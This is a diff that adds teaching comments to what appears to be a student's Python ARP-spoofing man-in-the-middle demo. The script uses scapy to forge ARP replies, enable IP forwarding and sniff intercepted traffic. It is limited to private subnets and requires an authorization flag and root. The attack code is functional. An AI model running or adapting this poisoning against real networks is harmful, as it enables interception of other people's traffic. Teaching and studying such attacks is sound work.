@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+####### EXPLANATION: imports need for the CLI and execution
 import argparse
 import ipaddress
 import os
@@ -13,8 +14,9 @@ import time
 
 # TODO: use for later -> https://www.kernel.org/doc/html/latest/networking/ip-sysctl.html
 
-# the main fn
+####### EXPLANATION: main fn that controls the execution in our demo
 def main():
+    ####### EXPLANATION: argument parser for CLI
     # how this works: adds arguments to the cli and if theyre required or not. this is so you can run it straight from the terminal.
     # HELP USED HERE: https://docs.python.org/3/library/argparse.html
     parser = argparse.ArgumentParser(description="our mitm demo")
@@ -32,7 +34,8 @@ def main():
 
     #NOTE
     #LINUX restricts some networks ops needed for this program which is why it has to be run at root w/ privileges
-    
+
+    ####### EXPLANATION: ip address validation
     try:
         # so this is complicated but its ipaddress work, i found the python docs very helpful for this usecase
         # https://docs.python.org/3/library/ipaddress.html
@@ -41,6 +44,7 @@ def main():
         network = ipaddress.IPv4Network(args.cidr)
         # for this here i had to find the reserved ip addrs that kinda re covered in the work/textbook but i found the most answers with this source:
         # https://datatracker.ietf.org/doc/html/rfc1918
+        ####### EXPLANATION: three private ip ranges
         private = [ipaddress.IPv4Network(n) for n in ("10.0.0.0/8", "172.16.0.0/12", "192.168.0.0/16")]
         if not 24 <= network.prefixlen <= 30 or not any(network.subnet_of(n) for n in private):
             raise ValueError("use a priv network between /24 and /30.")
@@ -51,10 +55,12 @@ def main():
 
     target, gateway = str(target), str(gateway)
     print(f"Target: {target} | Gateway: {gateway} | Interface: {args.interface}")
+    ####### EXPLANATION: does the dry run!
     if not args.execute:
         print("dry run details: no packets sent.")
         return
     if not (args.i_have_authorization and args.enable_forwarding):
+        ####### EXPLANATION: forces user to say they have authorization to prevent misuse or unintentional misuse
         parser.error("Active mode requires --i-have-authorization and --enable-forwarding.")
     # SPECIFICALLY getuid i found the docs for that here: https://docs.python.org/3/library/os.html
     # needed for this project!
@@ -69,6 +75,7 @@ def main():
     # https://www.youtube.com/watch?v=Ita2mO1KVNk //IMPORTANT
     from scapy.all import ARP, Ether, IP, Raw, get_if_hwaddr, sendp, sniff, srp
 
+    ####### EXPLANATION: for mac validation
     def get_mac(ip):
         replies, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
                          iface=args.interface, timeout=2, retry=2, verbose=False)
@@ -76,6 +83,7 @@ def main():
             raise RuntimeError(f"No ARP response from {ip}")
         return replies[0][1].hwsrc
 
+    ####### EXPLANATION: arp packet structures defined here and network restoration
     def arp_reply(sender_ip, sender_mac, receiver_ip, receiver_mac):
         return Ether(src=sender_mac, dst=receiver_mac) / ARP(
             op=2, psrc=sender_ip, hwsrc=sender_mac, pdst=receiver_ip, hwdst=receiver_mac)
@@ -92,6 +100,7 @@ def main():
     # https://docs.python.org/3/library/threading.html
     stop = threading.Event()
     ready = threading.Event()
+    ####### EXPLANATION: for logging all errors, if any
     errors = []
 
     # so this is specifically for showing intercepted packets.
@@ -125,15 +134,18 @@ def main():
             stop.set()
             ready.set()
 
+    ####### EXPLANATION:  linux forwarding config
     forwarding = Path("/proc/sys/net/ipv4/ip_forward")
     original = forwarding.read_text().strip()
     worker = threading.Thread(target=capture, daemon=True)
     changed = False
 
+    ####### EXPLANATION: stops the program
     def request_stop(*_):
         stop.set()
 
     signal.signal(signal.SIGTERM, request_stop)
+    ####### EXPLANATION: main try block that does the whole execution! if errors its safe because its inthe try block
     try:
         
         worker.start()
@@ -165,8 +177,9 @@ def main():
     if errors:
         raise RuntimeError(f"Packet capture failed: {errors[0]}")
 
-
+####### EXPLANATION: main python entrance,
 if __name__ == "__main__":
+# useful if needed: https://stackoverflow.com/questions/419163/what-does-if-name-main-do
     try:
         main()
     except (OSError, RuntimeError, ImportError) as error:
